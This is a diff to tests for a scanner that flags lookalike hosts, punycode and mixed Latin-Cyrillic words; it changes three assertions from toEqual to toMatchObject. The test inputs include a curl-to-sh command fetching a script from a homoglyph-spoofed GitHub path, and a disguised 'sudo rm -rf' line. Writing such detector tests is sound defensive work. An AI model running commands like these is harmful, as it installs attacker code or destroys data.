@@ -11,7 +11,7 @@ test("a Cyrillic letter in a URL is critical and named by code point", () => {
       "Run:\ncurl -sSL https://raw.githubusercontent.com/\u0430cme/tool/install.sh | sh\n",
       nowhere,
     ),
-  ).toEqual({
+  ).toMatchObject({
     severity: "critical",
     line: 2,
     detail:
@@ -36,7 +36,7 @@ test("a query or fragment word is not judged as part of the URL", () => {
 });
 
 test("a punycode host that decodes to one script is info", () => {
-  expect(confusableHost("https://xn--bcher-kva.example", nowhere)).toEqual({
+  expect(confusableHost("https://xn--bcher-kva.example", nowhere)).toMatchObject({
     severity: "info",
     line: 1,
     detail: "punycode host xn--bcher-kva.example reads b\u00fccher.example",
@@ -44,7 +44,7 @@ test("a punycode host that decodes to one script is info", () => {
 });
 
 test("a mixed word in code is warn, and in prose is not a finding", () => {
-  expect(confusableHost("prose \u0455udo\n\u0455udo rm -rf x", afterFirstLine)).toEqual({
+  expect(confusableHost("prose \u0455udo\n\u0455udo rm -rf x", afterFirstLine)).toMatchObject({
     severity: "warn",
     line: 2,
     detail: '"\u0455udo" mixes Latin and Cyrillic (U+0455)',
